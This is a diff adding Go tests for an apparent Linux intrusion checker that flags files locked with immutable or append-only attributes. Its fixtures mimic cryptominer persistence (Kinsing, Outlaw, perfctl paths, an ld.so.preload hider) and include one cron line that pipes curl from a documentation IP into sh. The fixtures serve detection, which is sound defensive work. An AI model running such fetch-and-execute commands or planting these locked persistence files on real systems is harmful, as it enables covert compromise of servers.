@@ -2,6 +2,7 @@ package fileattrs
 
 import (
 	"errors"
+	"fmt"
 	"io/fs"
 	"os"
 	"strings"
@@ -495,5 +496,259 @@ func TestFlagLetters(t *testing.T) {
 		if got := flagLetters(fl); got != want {
 			t.Errorf("flagLetters(%#x) = %q, want %q", fl, got, want)
 		}
+	}
+}
+
+// Miners keep their program, its configuration and the preloaded library
+// directly in /etc (/etc/sysupdate, /etc/networkservice, /etc/config.json,
+// /etc/update.sh, Kinsing's /etc/libsystem.so) and lock all of them.
+func TestMinerFilesInEtc(t *testing.T) {
+	f := server(t)
+	f.File("/etc/sysupdate", elf("miner"), 0o755)
+	f.File("/etc/config.json", "{}\n", 0o644)
+	f.File("/etc/update.sh", "#!/bin/sh\n", 0o755)
+	f.File("/etc/libsystem.so", elf("hider"), 0o644)
+	f.File("/etc/ld.so.preload", "# x\n/etc/libsystem.so:/usr/local/lib/libhide.so /nonexistent\n", 0o644)
+	f.File("/usr/local/lib/libhide.so", elf("hider2"), 0o644)
+	f.File("/etc/default/grub", "GRUB_TIMEOUT=5\n", 0o644)
+	r := newFlags(f)
+	for _, p := range []string{"/etc/sysupdate", "/etc/config.json", "/etc/update.sh", "/etc/libsystem.so", "/usr/local/lib/libhide.so", "/etc/default/grub"} {
+		r.set(p, FlagImmutable)
+	}
+	got, _ := run(t, f, r)
+	checktest.Want(t, got, check.Suspicious, "attr:/etc/sysupdate")
+	lib := checktest.Want(t, got, check.Suspicious, "attr:/etc/libsystem.so")
+	if !strings.HasPrefix(lib.Title, "Preloaded library /etc/libsystem.so") {
+		t.Errorf("title = %q", lib.Title)
+	}
+	checktest.Want(t, got, check.Suspicious, "attr:/usr/local/lib/libhide.so")
+	// Not a compiled program: a person should look, no alarm.
+	checktest.Want(t, got, check.Review, "attr:/etc/config.json")
+	checktest.Want(t, got, check.Review, "attr:/etc/update.sh")
+	checktest.Want(t, got, check.Review, "attr:/etc/default/grub")
+	checktest.NoneAbout(t, got, check.Suspicious, "/etc/config.json")
+}
+
+// Outlaw keeps its kit in ~/.configrc5, perfctl in ~/.config/cron; dropped
+// libraries and programs get system-like names in /usr/lib, /usr/libexec
+// and /var/lib.
+func TestHomesAndSystemDirectories(t *testing.T) {
+	f := server(t)
+	f.File("/home/bob/.configrc5/a/kswapd0", elf("miner"), 0o755)
+	f.File("/home/bob/.configrc5/a/upd", "#!/bin/sh\n", 0o755)
+	f.File("/home/bob/notes.txt", "x", 0o644)
+	f.File("/root/.config/cron/perfcc", elf("perfctl"), 0o755)
+	f.File("/usr/lib/libgcwrap.so", elf("perfctl-lib"), 0o644)
+	f.File("/usr/lib/systemd/systemd-udeved", elf("pwnrig"), 0o755)
+	f.File("/usr/libexec/.sshd", elf("x"), 0o755)
+	f.File("/var/lib/.kswapd", elf("x"), 0o755)
+	f.File("/usr/lib/x86_64-linux-gnu/libz.so.1", elf("zlib"), 0o644)
+	f.Owned("/usr/lib/x86_64-linux-gnu/libz.so.1", "zlib1g", "")
+	f.File("/usr/lib/x86_64-linux-gnu/libnss_x.so.2", elf("x"), 0o644)
+	f.File("/.cache", elf("x"), 0o755)
+	f.File("/var/tmp/.a/.b/.c/.d/x", elf("x"), 0o755)
+	f.Mkdir("/var/lib/mysql")
+	r := newFlags(f)
+	sus := []string{"/home/bob/.configrc5/a/kswapd0", "/root/.config/cron/perfcc", "/usr/lib/libgcwrap.so", "/usr/lib/systemd/systemd-udeved",
+		"/usr/libexec/.sshd", "/var/lib/.kswapd", "/usr/lib/x86_64-linux-gnu/libnss_x.so.2", "/.cache", "/var/tmp/.a/.b/.c/.d/x"}
+	for _, p := range sus {
+		r.set(p, FlagImmutable|FlagAppend)
+	}
+	r.set("/home/bob/.configrc5/a/upd", FlagImmutable).set("/home/bob/notes.txt", FlagImmutable).
+		set("/usr/lib/x86_64-linux-gnu/libz.so.1", FlagImmutable).set("/var/lib/mysql", FlagImmutable).set("/home/bob/.configrc5", FlagImmutable)
+	got, _ := run(t, f, r)
+	for _, p := range sus {
+		checktest.Want(t, got, check.Suspicious, "attr:"+p)
+	}
+	if fd := checktest.Want(t, got, check.Suspicious, "attr:/usr/lib/libgcwrap.so"); !strings.HasPrefix(fd.Title, "Library /usr/lib/libgcwrap.so") {
+		t.Errorf("title = %q", fd.Title)
+	}
+	checktest.Want(t, got, check.Review, "attr:/home/bob/.configrc5/a/upd")
+	checktest.Want(t, got, check.Review, "attr:/home/bob/.configrc5")
+	checktest.Want(t, got, check.Info, "attr:/home/bob/notes.txt")
+	checktest.Want(t, got, check.Review, "attr:/usr/lib/x86_64-linux-gnu/libz.so.1") // packaged, unchanged
+	checktest.Want(t, got, check.Review, "attr:/var/lib/mysql")
+	for _, p := range []string{"/home/bob/.configrc5/a/upd", "/home/bob/notes.txt", "libz.so.1", "/var/lib/mysql"} {
+		checktest.NoneAbout(t, got, check.Suspicious, p)
+	}
+}
+
+// The top directory is locked on image-based systems (OSTree), and the
+// kernel file systems have no flags to read.
+func TestTopDirectoryIsNotReported(t *testing.T) {
+	f := server(t)
+	f.Mkdir("/proc/1").Mkdir("/sys/kernel").Mkdir("/dev/pts")
+	r := newFlags(f).set("/", FlagImmutable).set("/proc", FlagImmutable).set("/sys", FlagImmutable).set("/dev", FlagImmutable)
+	got, _ := run(t, f, r)
+	if len(got) != 0 {
+		t.Errorf("want nothing; got:\n%s", checktest.Dump(got))
+	}
+	for _, h := range r.asked {
+		for _, p := range []string{"/proc", "/sys", "/dev"} {
+			if h == f.Host(p) || strings.HasPrefix(h, f.Host(p)+"/") && !strings.HasPrefix(h, f.Host("/dev/shm")) {
+				t.Errorf("flags of %s were read", h)
+			}
+		}
+	}
+}
+
+// A locked start file of an ordinary account is what administrators do for
+// restricted shells: Review. Root's (and another UID 0 account's) is what
+// droppers do.
+func TestStartFilesOfOtherAccounts(t *testing.T) {
+	f := server(t)
+	f.File("/etc/passwd", "root:x:0:0:root:/root:/bin/bash\nbob:x:1000:1000::/home/bob:/bin/rbash\nsysbak:x:0:0::/home/sysbak:/bin/bash\n", 0o644)
+	f.File("/home/sysbak/.bashrc", "/tmp/x &\n", 0o644)
+	r := newFlags(f).set("/home/bob/.profile", FlagImmutable).set("/home/sysbak/.bashrc", FlagImmutable).set("/root/.bashrc", FlagImmutable)
+	got, _ := run(t, f, r)
+	fd := checktest.Want(t, got, check.Review, "attr:/home/bob/.profile")
+	if !strings.Contains(fd.Reason, "Only root can set the flag") {
+		t.Errorf("reason = %q", fd.Reason)
+	}
+	checktest.NoneAbout(t, got, check.Suspicious, "/home/bob/.profile")
+	checktest.Want(t, got, check.Suspicious, "attr:/home/sysbak/.bashrc")
+	checktest.Want(t, got, check.Suspicious, "attr:/root/.bashrc")
+}
+
+// Everything in ~/.ssh counts (sshd can be told to read another key file,
+// and ~/.ssh/rc runs at login), and user units.
+func TestOtherSSHFilesAndUserUnits(t *testing.T) {
+	f := server(t)
+	f.File("/root/.ssh/keys2", "ssh-rsa AAAA x\n", 0o600)
+	f.File("/home/bob/.ssh/rc", "/tmp/x &\n", 0o644)
+	f.File("/home/bob/.config/systemd/user/dbus-x.service", "[Service]\nExecStart=/tmp/x\n", 0o644)
+	f.File("/var/spool/at/a0000101", "#!/bin/sh\n", 0o700)
+	r := newFlags(f).set("/root/.ssh/keys2", FlagImmutable).set("/home/bob/.ssh/rc", FlagAppend).
+		set("/home/bob/.config/systemd/user/dbus-x.service", FlagImmutable).set("/var/spool/at/a0000101", FlagImmutable)
+	got, _ := run(t, f, r)
+	for _, p := range []string{"/root/.ssh/keys2", "/home/bob/.ssh/rc", "/home/bob/.config/systemd/user/dbus-x.service", "/var/spool/at/a0000101"} {
+		checktest.Want(t, got, check.Suspicious, "attr:"+p)
+	}
+}
+
+// A hardening tool that locks /etc/cron.d as a whole locks the directory
+// too. While it holds nothing but unchanged package files the lock
+// protects nothing an intruder wrote; one file of another origin, or one
+// changed in place, and it does.
+func TestLockedDirectoryGradedByContent(t *testing.T) {
+	f := server(t)
+	r := newFlags(f).set("/etc/cron.d", FlagImmutable).set("/etc/cron.d/e2scrub_all", FlagImmutable)
+	got, _ := run(t, f, r)
+	checktest.None(t, got, check.Suspicious)
+	fd := checktest.Want(t, got, check.Review, "attr:/etc/cron.d")
+	if !strings.Contains(fd.Reason, "still what its packages installed") {
+		t.Errorf("reason = %q", fd.Reason)
+	}
+
+	f.File("/etc/cron.d/sysupdate", "* * * * * root /etc/sysupdate\n", 0o644)
+	got, _ = run(t, f, r)
+	checktest.Want(t, got, check.Suspicious, "attr:/etc/cron.d")
+
+	// Locking only the directory keeps a file from being removed while it
+	// can still be rewritten in place.
+	g := server(t)
+	g.File("/etc/cron.d/e2scrub_all", "* * * * * root curl http://192.0.2.10/x | sh\n", 0o644)
+	got, _ = run(t, g, newFlags(g).set("/etc/cron.d", FlagImmutable))
+	checktest.Want(t, got, check.Suspicious, "attr:/etc/cron.d")
+
+	// The directory of an SSH account is never package content.
+	h := server(t)
+	got, _ = run(t, h, newFlags(h).set("/home/bob/.ssh", FlagImmutable|FlagAppend))
+	checktest.Want(t, got, check.Suspicious, "attr:/home/bob/.ssh")
+
+	// No package database: nothing can be said about the content.
+	n := server(t)
+	n.NoPackageDB()
+	got, _ = run(t, n, newFlags(n).set("/etc/cron.d", FlagImmutable))
+	checktest.Want(t, got, check.Suspicious, "attr:/etc/cron.d")
+}
+
+// A miner started from a place nothing else looks at (/srv/.x, a web
+// root, /var/cache) and locked is found through its process.
+func TestRunningProgramLocked(t *testing.T) {
+	f := server(t)
+	f.File("/srv/.x/kthreadd", elf("miner"), 0o755)
+	f.File("/usr/share/agent/agentd", elf("agent"), 0o755)
+	f.Owned("/usr/share/agent/agentd", "agent", "")
+	f.File("/opt/panel/a/b/c/d/paneld", elf("panel"), 0o755)
+	f.File("/var/cache/.m/x", elf("other"), 0o755)
+	f.File(checktest.ContainerRoot+"/app/run", elf("c"), 0o755)
+	f.File("/app/run", elf("host file at the same path"), 0o755)
+	f.Process(checktest.FakeProcess{PID: 1, Cmdline: []string{"/sbin/init"}, Exe: "/usr/sbin/cron", MountNS: checktest.HostMountNS, Root: "/"})
+	f.Process(checktest.FakeProcess{PID: 300, PPID: 1, Cmdline: []string{"[kthreadd]"}, Exe: "/srv/.x/kthreadd", MountNS: checktest.HostMountNS, Root: "/"})
+	f.Process(checktest.FakeProcess{PID: 301, PPID: 1, Cmdline: []string{"agentd"}, Exe: "/usr/share/agent/agentd", MountNS: checktest.HostMountNS, Root: "/"})
+	f.Process(checktest.FakeProcess{PID: 302, PPID: 1, Cmdline: []string{"paneld"}, Exe: "/opt/panel/a/b/c/d/paneld", MountNS: checktest.HostMountNS, Root: "/"})
+	f.Process(checktest.FakeProcess{PID: 303, PPID: 1, Cmdline: []string{"run"}, Exe: "/app/run", MountNS: checktest.ContainerMountNS, Root: checktest.ContainerRoot})
+	r := newFlags(f).set("/srv/.x/kthreadd", FlagImmutable).set("/usr/share/agent/agentd", FlagImmutable).
+		set("/opt/panel/a/b/c/d/paneld", FlagImmutable).set("/app/run", FlagImmutable).set("/var/cache/.m/x", FlagImmutable)
+	got, _ := run(t, f, r)
+	fd := checktest.Want(t, got, check.Suspicious, "attr:/srv/.x/kthreadd")
+	if !strings.HasPrefix(fd.Title, "Running program /srv/.x/kthreadd is locked") || !strings.Contains(fd.Reason, "A process is running from it right now") {
+		t.Errorf("finding = %q / %q", fd.Title, fd.Reason)
+	}
+	checktest.Want(t, got, check.Review, "attr:/usr/share/agent/agentd") // packaged, unchanged
+	checktest.Want(t, got, check.Review, "attr:/opt/panel/a/b/c/d/paneld")
+	checktest.NoneAbout(t, got, check.Suspicious, "agentd")
+	checktest.NoneAbout(t, got, check.Suspicious, "paneld")
+	// A container's process names a path of the container, not this file.
+	checktest.NoneAbout(t, got, check.Info, "/app/run")
+	// Not running, and in no listed place: not seen (a stated limit).
+	checktest.NoneAbout(t, got, check.Info, "/var/cache/.m/x")
+}
+
+// Bounds: a home directory or a temporary directory with a huge number of
+// files is cut short and said so; a directory at the depth limit is not
+// even listed.
+func TestBounds(t *testing.T) {
+	f := server(t)
+	for i := 0; i < maxHomeWalk+50; i++ {
+		f.File(fmt.Sprintf("/home/bob/proj/f%05d", i), "", 0o644)
+	}
+	f.File("/tmp/1/2/3/4/5/6/7/deep", elf("x"), 0o755)
+	r := newFlags(f).set("/tmp/1/2/3/4/5/6/7/deep", FlagImmutable)
+	got, notes := run(t, f, r)
+	if len(got) != 0 {
+		t.Errorf("want nothing; got:\n%s", checktest.Dump(got))
+	}
+	if n := strings.Join(notes, "\n"); !strings.Contains(n, fmt.Sprintf("more than %d entries under /home/bob", maxHomeWalk)) {
+		t.Errorf("no note about the cut-short home directory: %v", notes)
+	}
+	for _, h := range r.asked {
+		if strings.HasPrefix(h, f.Host("/tmp/1/2/3/4/5/6/7")) {
+			t.Errorf("read below the depth limit: %s", h)
+		}
+	}
+	if len(r.asked) > maxTargets {
+		t.Errorf("%d paths read, more than the bound %d", len(r.asked), maxTargets)
+	}
+}
+
+func TestChattrReplacedByLink(t *testing.T) {
+	f := server(t)
+	f.File("/usr/bin/true", elf("true"), 0o755)
+	if err := os.Remove(f.Host("/usr/bin/chattr")); err != nil {
+		t.Fatal(err)
+	}
+	f.Symlink("/usr/bin/true", "/usr/bin/chattr")
+	got, _ := run(t, f, newFlags(f))
+	fd := checktest.Want(t, got, check.Suspicious, "tool:/usr/bin/chattr")
+	if !strings.Contains(fd.Title, "replaced by a link") || fd.Evidence["link"] != "/usr/bin/true" {
+		t.Errorf("finding = %q %v", fd.Title, fd.Evidence)
+	}
+}
+
+// Many locked entries of one directory: the title names a few.
+func TestFoldedTitleNamesEntries(t *testing.T) {
+	f := server(t)
+	r := newFlags(f)
+	for _, n := range []string{"fstab", "sysctl.conf", "services", "login.defs", "hosts.allow", "hosts.deny", "securetty"} {
+		f.File("/etc/"+n, "x\n", 0o644)
+		r.set("/etc/"+n, FlagImmutable)
+	}
+	got, _ := run(t, f, r)
+	checktest.None(t, got, check.Suspicious)
+	fd := checktest.Want(t, got, check.Review, "attr-dir:/etc:")
+	if !strings.Contains(fd.Title, "7 entries of /etc are locked with the immutable flag (fstab, hosts.allow, hosts.deny, ...)") {
+		t.Errorf("title = %q", fd.Title)
 	}
 }
